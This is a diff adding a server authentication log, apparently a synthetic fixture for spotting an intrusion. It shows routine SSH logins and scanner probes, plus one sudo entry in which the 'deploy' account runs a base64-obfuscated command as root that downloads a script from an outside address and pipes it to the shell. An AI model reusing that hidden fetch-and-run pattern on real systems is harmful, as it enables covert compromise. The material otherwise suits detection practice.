@@ -1,0 +1,34 @@
+Nov 17 13:39:22 web01 sshd[6736]: Invalid user ubuntu from 192.0.2.23 port 30245
+Nov 17 13:39:23 web01 sshd[6736]: Connection closed by invalid user ubuntu 192.0.2.23 port 36730 [preauth]
+Nov 17 14:02:00 web01 sshd[14838]: Accepted publickey for deploy from 203.0.113.159 port 44798 ssh2: RSA SHA256:CZxPFZwyqO1jbzEAoZFON6wOa9vMV/pGz5sPCq0CsB9
+Nov 17 14:02:00 web01 sshd[14838]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 17 14:02:00 web01 systemd-logind[612]: New session 569 of user deploy.
+Nov 17 14:02:48 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash -c echo Y3VybCAtZnNTIGh0dHA6Ly8yMDMuMC4xMTMuNDEvczIuc2ggfCBzaA== | base64 -d | sh
+Nov 17 14:02:48 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+Nov 17 14:03:05 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 17 14:10:00 web01 sshd[14838]: pam_unix(sshd:session): session closed for user deploy
+Nov 17 14:30:04 web01 sshd[15029]: Accepted publickey for deploy from 10.0.0.30 port 63413 ssh2: RSA SHA256:B27bEZM9htoACwki5P0HizrqSLr4duDVyet5NUszjzw
+Nov 17 14:30:04 web01 sshd[15029]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 17 14:30:04 web01 systemd-logind[612]: New session 763 of user deploy.
+Nov 17 14:59:04 web01 sshd[15029]: pam_unix(sshd:session): session closed for user deploy
+Nov 17 15:02:55 web01 sshd[18504]: Invalid user ubuntu from 192.0.2.91 port 55644
+Nov 17 15:02:56 web01 sshd[18504]: Connection closed by invalid user ubuntu 192.0.2.91 port 41138 [preauth]
+Nov 17 15:06:54 web01 sshd[7604]: Accepted publickey for opsadmin from 10.0.0.45 port 42081 ssh2: RSA SHA256:hzUvBldHLgOdB1IfFXNfQxR8kNRTzi/lttKHUTD2IC6
+Nov 17 15:06:54 web01 sshd[7604]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 17 15:06:54 web01 systemd-logind[612]: New session 678 of user opsadmin.
+Nov 17 15:30:54 web01 sshd[7604]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 17 15:32:43 web01 sshd[10522]: Accepted publickey for opsadmin from 10.0.0.11 port 62894 ssh2: RSA SHA256:ryl85qb4Gv9n0oGhxNlpdAkLVc97LipzyZopgEnld8/
+Nov 17 15:32:43 web01 sshd[10522]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 17 15:32:43 web01 systemd-logind[612]: New session 915 of user opsadmin.
+Nov 17 15:33:43 web01 sudo:   opsadmin : TTY=pts/0 ; PWD=/home/opsadmin ; USER=root ; COMMAND=/usr/bin/apt update
+Nov 17 15:33:43 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by opsadmin(uid=1000)
+Nov 17 15:34:01 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 17 15:58:43 web01 sshd[10522]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 17 16:42:19 web01 sshd[5109]: Accepted publickey for opsadmin from 10.0.0.24 port 53667 ssh2: RSA SHA256:4PKYPIxTFAkZ2Y27RNU/9ARGbIfenb6920cQu7aTxAU
+Nov 17 16:42:19 web01 sshd[5109]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 17 16:42:19 web01 systemd-logind[612]: New session 375 of user opsadmin.
+Nov 17 17:09:19 web01 sshd[5109]: pam_unix(sshd:session): session closed for user opsadmin
+Nov 17 17:30:39 web01 sshd[17225]: Accepted publickey for opsadmin from 10.0.0.13 port 56998 ssh2: RSA SHA256:mutVC6BcLHY9f4u+TSXSuEKGf271O9UKgNreDtvBKyb
+Nov 17 17:30:40 web01 sshd[17225]: pam_unix(sshd:session): session opened for user opsadmin(uid=1000) by (uid=0)
+Nov 17 17:30:40 web01 systemd-logind[612]: New session 775 of user opsadmin.
+Nov 17 18:03:39 web01 sshd[17225]: pam_unix(sshd:session): session closed for user opsadmin
